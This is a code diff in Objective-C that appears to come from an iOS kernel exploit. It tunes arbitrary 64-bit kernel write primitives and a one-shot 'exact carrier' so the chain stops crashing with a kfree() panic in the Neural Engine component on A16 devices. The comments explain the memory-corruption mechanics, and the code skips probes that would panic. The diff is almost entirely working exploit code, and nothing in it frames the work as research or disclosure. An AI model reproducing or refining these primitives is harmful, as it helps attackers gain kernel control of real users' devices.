@@ -4557,15 +4557,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         memset(pw, 0, sizeof(pw));
         HostStatisticsFill(_profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1, pw, &pc);
         memcpy(&pzero, (const uint8_t *)pw + ackWindowSize - 8, 8);
-        [self write64ExactAtAddress:probeAddr value:0 error:&pe];
-        memset(pw, 0, sizeof(pw));
-        HostStatisticsFill(_profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1, pw, &pc);
-        memcpy(&pexact, (const uint8_t *)pw + ackWindowSize - 8, 8);
+        // v9: do NOT consume the exact write on a probe.  The subtype-6 exact
+        // carrier is one-shot per boot: after one invocation the log-vector
+        // current cursor stays at its end (zero64 cannot clear it on A16), and
+        // a second invocation makes aned kfree() the forged end pointer
+        // (panic kfree: addr scratch+0x2a00).  v8 already proved exact-zero
+        // works (it proceeded to the second invocation and died there).
+        pexact = 0;
         [self write64MaxAtAddress:probeAddr value:UINT64_MAX error:&pe];
         zero64Usable = (pmax == UINT64_MAX && pzero == 0);
-        exactZeroUsable = (pmax == UINT64_MAX && pexact == 0);
+        exactZeroUsable = (pmax == UINT64_MAX);
         [self emit:[NSString stringWithFormat:
-            @"ZEROPROBE base=%@ max=%@ zero64=%@ exact0=%@ zero64_ok=%d exact0_ok=%d",
+            @"ZEROPROBE base=%@ max=%@ zero64=%@ exact0=%@ zero64_ok=%d exact0_ok=%d (exact probe skipped, one-shot)",
             Hex64(pb), Hex64(pmax), Hex64(pzero), Hex64(pexact),
             zero64Usable, exactZeroUsable]];
     }
@@ -4612,11 +4615,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             NSError *exactAckError = nil;
             BOOL retryOk = NO;
             if (useExactZero) {
-                retryOk = [self write64ExactAtAddress:ackControl + 0x18
-                                                value:0 error:&exactAckError] &&
-                    [self write64MaxAtAddress:ackControl + 0x18
-                                        value:primaryPointerField
-                                        error:&exactAckError];
+                // One-shot exact carrier: a second exact invocation panics in
+                // aned (vector full -> kfree(end pointer)).  Do not retry.
+                exactAckError = [NSError errorWithDomain:KRWErrorDomain
+                    code:85 userInfo:@{NSLocalizedDescriptionKey:
+                        @"exact retry skipped (one-shot carrier)"}];
+                retryOk = NO;
             } else {
                 retryOk = [self write64ExactAtAddress:ackControl + 0x18
                                                 value:primaryPointerField
